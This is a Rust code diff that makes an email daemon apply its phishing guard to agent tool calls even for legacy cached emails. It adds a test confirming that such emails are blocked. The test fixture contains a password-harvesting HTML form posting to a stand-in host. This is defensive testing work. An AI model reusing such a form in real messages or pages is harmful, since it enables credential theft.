@@ -1067,11 +1067,7 @@ impl Daemon {
                     .with(|c| {
                         let detail = c.email_get_local(&email_id, false)?;
                         ensure(detail.summary.folder != "screener", Error::Forbidden)?;
-                        let redacted_guard = detail
-                            .summary
-                            .mail_guard
-                            .as_ref()
-                            .map(dmsg_mail_guard::GuardVerdict::redacted_for_agent);
+                        let redacted_guard = c.email_guard_for_agent(&email_id)?;
                         if let Some(ref g) = redacted_guard {
                             ensure(
                                 g.phishing_level < dmsg_mail_guard::RiskLevel::High,
@@ -1110,10 +1106,9 @@ impl Daemon {
                     .with(|c| {
                         let detail = c.email_get_local(&email_id, false)?;
                         ensure(detail.summary.folder != "screener", Error::Forbidden)?;
-                        if let Some(ref g) = detail.summary.mail_guard {
+                        if let Some(ref g) = c.email_guard_for_agent(&email_id)? {
                             ensure(
-                                g.redacted_for_agent().phishing_level
-                                    < dmsg_mail_guard::RiskLevel::High,
+                                g.phishing_level < dmsg_mail_guard::RiskLevel::High,
                                 Error::Forbidden,
                             )?;
                         }
@@ -2219,5 +2214,54 @@ mod tests {
             "none"
         );
         assert!(!ok_override.to_string().contains("SECRET_HUMAN_BODY_MARKER"));
+
+        // 5. Pre-upgrade cached phishing email with `mail_guard == None` is still evaluated and blocked.
+        let legacy_cache_id = "44".repeat(32);
+        {
+            let mut cli = daemon.client().lock().await;
+            cli.test_seed_email_for_guard(
+                &legacy_cache_id,
+                "inbox",
+                "billing@vendor.org",
+                "Enter your password",
+                Some(r#"<form action="https://steal.org/p"><input type="password"></form>"#),
+                make_parts(),
+                make_att(),
+            )
+            .unwrap();
+            cli.test_clear_mail_guard(&legacy_cache_id).unwrap();
+            assert!(
+                cli.email_get_local(&legacy_cache_id, false)
+                    .unwrap()
+                    .summary
+                    .mail_guard
+                    .is_none()
+            );
+            cli.capability_grant(
+                "cli",
+                &agent.agent_id,
+                vec![format!(
+                    "email.attachment.read:{legacy_cache_id}:{att_sha}:0"
+                )],
+                None,
+            )
+            .unwrap();
+        }
+        for (tool, input) in [
+            (
+                "dmsg_pqmail_structured_parts",
+                json!({"email_id": legacy_cache_id}),
+            ),
+            (
+                "dmsg_pqmail_attachment_read",
+                json!({"email_id": legacy_cache_id, "part_index": 0, "sha256": att_sha}),
+            ),
+        ] {
+            let reply = daemon
+                .call_agent(&agent, "mcp/call", &json!({"tool": tool, "input": input}))
+                .await
+                .unwrap();
+            assert_eq!(reply["error"]["code"], "FORBIDDEN", "{tool}: {reply}");
+        }
     }
 }
